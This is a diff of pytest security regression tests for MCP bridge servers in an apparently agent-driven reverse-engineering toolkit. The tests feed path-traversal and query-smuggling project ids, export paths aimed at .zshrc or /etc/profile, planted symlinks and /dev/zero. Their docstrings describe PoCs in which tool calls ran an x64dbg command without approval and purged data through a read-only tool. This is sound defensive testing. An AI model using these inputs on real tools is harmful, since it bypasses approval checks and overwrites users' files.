+    "abc123/..", "abc123?x=1", "abc123\n", "a" * 65, "abc 123",
+])
+def test_a_project_id_cannot_steer_the_bridge_to_another_route(retrace_server, project):
+    """chain_parse.py reached POST .../artifacts/<aid>/parse, which ran x64dbg__ExecCommand with no
+    approval (recorder_x64dbg.py logged the call); retrace_path_injection.py purged soft-deleted
+    projects from a read-classed tool. A bad id must stop before any request is sent."""
+    out = retrace_server.retrace_record_evidence(tool="x64dbg__ExecCommand", output="note",
+                                                 args_json="{}", project=project)
+    assert "invalid project id" in out
+    assert "invalid project id" in retrace_server.retrace_workflow(project=project)
+    assert "invalid project id" in retrace_server.retrace_findings(project=project)
+    assert retrace_server.sent == []
+
+
+def test_a_valid_project_id_reaches_only_its_own_route(retrace_server):
+    retrace_server.retrace_workflow(project="0a1b2c3d4e5f")
+    assert retrace_server.sent == [
+        ("POST", "http://127.0.0.1:8000/api/v1/projects/0a1b2c3d4e5f/agent-tools/workflow_status")]
+
+
+def test_the_bridge_refuses_a_dot_segment_or_query_in_any_path(retrace_server):
+    for path in ("/projects/x/../../retention/purge", "/projects/x?y=1", "/projects/x#frag"):
+        assert "refused" in retrace_server._call("GET", path)["error"]
+    assert retrace_server.sent == []
+
+
+def test_raw_export_cannot_write_outside_the_engagement_folder(retrace_server, tmp_path,
+                                                               monkeypatch):
+    """PoC raw_export_rc.py wrote target strings verbatim into a planted .zshrc."""
+    exports = tmp_path / "exports"
+    monkeypatch.setenv(retrace_server.EXPORT_DIR_ENV, str(exports))
+    home = tmp_path / "fake_home"
+    home.mkdir()
+    for dest in (str(home / ".zshrc"), "../fake_home/.zshrc", str(exports / ".." / "x.md"),
+                 "notes.sh"):
+        out = retrace_server.retrace_raw_export(save_to=dest, project="abc123")
+        assert out.startswith("refused:"), (dest, out)
+    assert not (home / ".zshrc").exists()
+
+    out = json.loads(retrace_server.retrace_raw_export(save_to="engagement.md", project="abc123"))
+    written = exports / "engagement.md"
+    assert out["saved_to"] == os.path.realpath(written)
+    assert written.read_text(encoding="utf-8").startswith("# export")
+    again = retrace_server.retrace_raw_export(save_to="engagement.md", project="abc123")
+    assert again.startswith("refused:") and "already exists" in again
+
+
+def test_a_refused_export_path_fetches_nothing(retrace_server, tmp_path, monkeypatch):
+    """The destination is checked before the unredacted dump is requested."""
+    monkeypatch.setenv(retrace_server.EXPORT_DIR_ENV, str(tmp_path / "exports"))
+    out = retrace_server.retrace_raw_export(save_to="/etc/profile", project="abc123")
+    assert out.startswith("refused:")
+    assert retrace_server.sent == []
+
+
+def test_raw_export_will_not_follow_a_planted_link(retrace_server, tmp_path, monkeypatch):
+    exports = tmp_path / "exports"
+    exports.mkdir()
+    monkeypatch.setenv(retrace_server.EXPORT_DIR_ENV, str(exports))
+    victim = tmp_path / "victim.md"
+    victim.write_text("original", encoding="utf-8")
+    try:
+        (exports / "report.md").symlink_to(victim)
+    except (OSError, NotImplementedError):
+        pytest.skip("symlinks unavailable")
+    out = retrace_server.retrace_raw_export(save_to="report.md", project="abc123")
+    assert out.startswith("refused:")
+    assert victim.read_text(encoding="utf-8") == "original"
+
+
+def test_raw_export_defaults_to_the_project_workspace(retrace_server, monkeypatch):
+    from reforge import workspace
+
+    monkeypatch.delenv(retrace_server.EXPORT_DIR_ENV, raising=False)
+    out = json.loads(retrace_server.retrace_raw_export(save_to="w12-default.md",
+                                                       project="w12proj"))
+    expected = workspace.project_dir("w12proj") / "exports" / "w12-default.md"
+    assert out["saved_to"] == os.path.realpath(expected)
+
+
+# --------------------------------------------------------------------------- driver size cap
+def test_driver_static_tools_refuse_devices_and_oversized_files(tmp_path, monkeypatch):
+    """PoC devzero.py: the static tools read a model-chosen path whole into memory."""
+    driver = _load("servers/driver_mcp.py", "driver_srv_t")
+    monkeypatch.setattr(driver, "MAX_FILE_BYTES", 1024)
+    big = tmp_path / "disk.img"
+    with open(big, "wb") as fh:
+        fh.truncate(4096)                                      # sparse: nothing is written
+    for tool in (driver.find_device_names, driver.list_ioctls, driver.driver_imports_audit,
+                 driver.driver_attack_surface):
+        assert "over the" in _call(tool, str(big)), tool
+    if os.path.exists("/dev/zero"):
+        assert "not found" in _call(driver.find_device_names, "/dev/zero")
+    small = tmp_path / "x.sys"
+    small.write_bytes("\\Device\\XYZ".encode("utf-16-le") + b"\x00\x00")
+    assert "over the" not in _call(driver.find_device_names, str(small))
